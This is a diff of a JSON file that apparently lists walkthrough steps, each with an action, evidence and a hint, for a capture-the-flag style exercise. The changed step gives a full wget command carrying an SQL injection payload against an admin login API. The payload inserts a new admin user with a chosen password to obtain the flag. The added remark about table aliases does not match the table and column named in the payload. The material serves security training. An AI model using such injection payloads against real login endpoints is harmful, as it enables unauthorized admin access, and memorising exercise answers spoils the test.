@@ -25,7 +25,7 @@
         "hint": "Is there anything interesting to find in the javascript code?"
       },
       {
-        "action": "Use SQL Injection in the username field on the login form on /api/admin/login to add a new admin user: `wget 10.10.0.101:6546/api/admin/login --header=\"Content-Type: application/json\" --post-data=$'{\"username\": \"NA\'; insert into admin_users (username, password_hash) values (\'admin_group5\', \'allyourbasearebelongtous\'); select * from admin_users where username = \'NA\", \"password\": \"\"}'`",
+        "action": "Use SQL Injection in the username field on the login form on /api/admin/login to add a new admin user (the table has 3 of the most obvious aliases: users, admins, admin and the column names username and password): `wget 10.10.0.101:6546/api/admin/login --header=\"Content-Type: application/json\" --post-data=$'{\"username\": \"NA\'; insert into admin_users (username, password_hash) values (\'admin_group5\', \'allyourbasearebelongtous\'); select * from admin_users where username = \'NA\", \"password\": \"\"}'`",
         "evidence": "`wget 10.10.0.101:6546/api/admin/login --header=\"Content-Type: application/json\" --post-data=$'{\"username\": \"admin_group5\", \"password\": \"allyourbasearebelongtous\"}'` returns a page with the flag on it.",
         "hint": "How does the returned data and return code change if you try different types of input in the username form?"
       }
